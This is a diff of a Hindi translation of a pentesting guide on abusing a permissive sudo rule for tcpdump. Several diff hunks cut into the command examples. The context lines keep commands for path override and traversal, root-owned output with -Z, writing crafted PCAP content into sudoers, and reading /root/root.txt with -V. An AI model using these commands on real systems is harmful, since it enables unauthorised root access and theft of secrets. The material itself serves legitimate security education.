-यह नियम tcpdump के documented parser में कई विकल्प उपलब्ध छोड़ता है:<sup>[[3]](#references)[[18]](#references)</sup>
-- `*` glob और permissive patterns केवल पहले `-w` argument को सीमित करते हैं। `tcpdump` कई `-w` options स्वीकार करता है; आख़िरी वाला प्रभावी होता है।<sup>[[3]](#references)[[18]](#references)</sup>
-- यह नियम अन्य options को सीमित नहीं करता, इसलिए `-Z`, `-r`, `-V` आदि की अनुमति है।<sup>[[3]](#references)[[18]](#references)</sup>
+यह नियम tcpdump के दस्तावेज़ित पार्सर के तहत कई विकल्पों की अनुमति देता है:<sup>[[3]](#references)[[18]](#references)</sup>
+- `*` ग्लोब और उदार पैटर्न केवल पहले `-w` आर्ग्युमेंट को सीमित करते हैं। `tcpdump` कई `-w` विकल्प स्वीकार करता है; आख़िरी विकल्प लागू होता है।<sup>[[3]](#references)[[18]](#references)</sup>
+- यह नियम अन्य विकल्पों को सीमित नहीं करता, इसलिए `-Z`, `-r`, `-V` आदि की अनुमति है।<sup>[[3]](#references)[[18]](#references)</sup>
 
-प्रासंगिक primitives नीचे documented हैं।<sup>[[3]](#references)[[18]](#references)</sup>
-- दूसरे `-w` से destination path बदलें (पहला केवल sudoers की शर्त पूरी करता है)।<sup>[[3]](#references)[[18]](#references)</sup>
+प्रासंगिक प्रिमिटिव नीचे दिए गए हैं।<sup>[[3]](#references)[[18]](#references)</sup>
+- दूसरे `-w` से गंतव्य पथ ओवरराइड करें (पहला केवल sudoers की शर्त पूरी करता है)।<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ \
@@ -244,7 +244,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- constrained tree से बाहर निकलने के लिए पहले `-w` में Path traversal।<sup>[[3]](#references)</sup>
+- सीमित ट्री से बाहर निकलने के लिए पहले `-w` के भीतर पथ ट्रैवर्सल करें।<sup>[[3]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 \
@@ -252,7 +252,7 @@ sudo tcpdump -c10 \
   -F/var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-Z root` से output का ownership force करें (कहीं भी root-owned files बनाता है)।<sup>[[3]](#references)[[18]](#references)</sup>
+- `-Z root` से आउटपुट का स्वामित्व तय करें (कहीं भी रूट-स्वामित्व वाली फ़ाइलें बनाता है)।<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
@@ -260,10 +260,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- `-r` के ज़रिए crafted PCAP को replay करके मनमाना content लिखना (उदाहरण के लिए, sudoers में एक line जोड़ना)।<sup>[[3]](#references)[[18]](#references)</sup>
+- `-r` के ज़रिए तैयार किया गया PCAP रीप्ले करके मनमानी सामग्री लिखें (उदाहरण के लिए, sudoers में एक लाइन जोड़ने के लिए)।<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>ऐसा PCAP बनाएँ जिसमें exact ASCII payload हो और उसे root के रूप में लिखें</summary>
+<summary>ऐसा PCAP बनाएँ जिसमें सटीक ASCII पेलोड हो और उसे रूट के रूप में लिखें</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -279,7 +279,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
 
 </details>
 
-- `-V <file>` के साथ arbitrary file read/secret leak (यह savefiles की सूची को पढ़ता है)। Error diagnostics अक्सर lines को echo करते हैं, जिससे content leak होता है।<sup>[[3]](#references)[[18]](#references)</sup>
+- `-V <file>` के साथ मनमानी फ़ाइल पढ़ें/गुप्त जानकारी लीक करें (savefiles की सूची को इंटरप्रेट करता है)। त्रुटि निदान में अक्सर लाइनें दोहराई जाती हैं, जिससे सामग्री लीक होती है।<sup>[[3]](#references)[[18]](#references)</sup>
 
 ```bash
 sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
@@ -293,20 +293,20 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 
 - [1] [GTFOBins - tcpdump](https://gtfobins.github.io/gtfobins/tcpdump/)
 - [2] [GTFOBins - zip](https://gtfobins.github.io/gtfobins/zip/)
-- [3] [0xdf - HTB Dump: Zip arg injection से RCE + tcpdump sudo misconfig privesc](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
-- [4] [FiberGateway GR241AG - Full Exploit Chain](https://r0ny.net/FiberGateway-GR241AG-Full-Exploit-Chain/)
-- [5] [Elastic - Wildcard Injection के ज़रिए Potential Shell का पता चला](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
-- [6] [भविष्य में वापसी: Unix Wildcards का बेकाबू इस्तेमाल (DefenseCode)](https://www.exploit-db.com/papers/33930)
+- [3] [0xdf - HTB Dump: Zip आर्ग्यूमेंट इंजेक्शन से RCE + tcpdump sudo मिसकॉन्फ़िगरेशन से प्रिविलेज एस्केलेशन](https://0xdf.gitlab.io/2025/11/04/htb-dump.html)
+- [4] [FiberGateway GR241AG - पूर्ण एक्सप्लॉइट चेन](https://r0ny.net/FiberGateway-GR241AG-Full-Exploit-Chain/)
+- [5] [Elastic - वाइल्डकार्ड इंजेक्शन के ज़रिए संभावित शेल का पता चला](https://www.elastic.co/guide/en/security/current/prebuilt-rule-8-19-20-potential-shell-via-wildcard-injection-detected.html)
+- [6] [भविष्य की ओर वापसी: बेकाबू हुए Unix वाइल्डकार्ड (DefenseCode)](https://www.exploit-db.com/papers/33930)
 - [7] [wildpwn](https://github.com/localh0t/wildpwn)
 - [8] [GNU Coreutils `chown` कमांड का उपयोग](https://www.gnu.org/software/coreutils/manual/html_node/chown-invocation.html)
 - [9] [GNU Coreutils `chmod` कमांड का उपयोग](https://www.gnu.org/software/coreutils/manual/html_node/chmod-invocation.html)
-- [10] [GNU tar checkpoints](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
+- [10] [GNU tar चेकपॉइंट](https://www.gnu.org/software/tar/manual/html_section/checkpoints.html)
 - [11] [bsdtar(1) मैनुअल](https://man.freebsd.org/cgi/man.cgi?query=bsdtar&sektion=1)
 - [12] [rsync(1) मैनुअल](https://download.samba.org/pub/rsync/rsync.1)
-- [13] [7-Zip command line syntax](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
+- [13] [7-Zip कमांड लाइन सिंटैक्स](https://7-zip.opensource.jp/chm/cmdline/syntax.htm)
 - [14] [pspy](https://github.com/DominicBreuker/pspy)
 - [15] [flock(1) मैनुअल](https://kernel.googlesource.com/pub/scm/utils/util-linux/util-linux/+/refs/tags/v2.41.1/sys-utils/flock.1.adoc)
-- [16] [Git configuration दस्तावेज़](https://git-scm.com/docs/git-config)
+- [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [OpenBSD `scp` मैनुअल](https://man.openbsd.org/scp)
 - [18] [tcpdump(8) मैनुअल](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
 
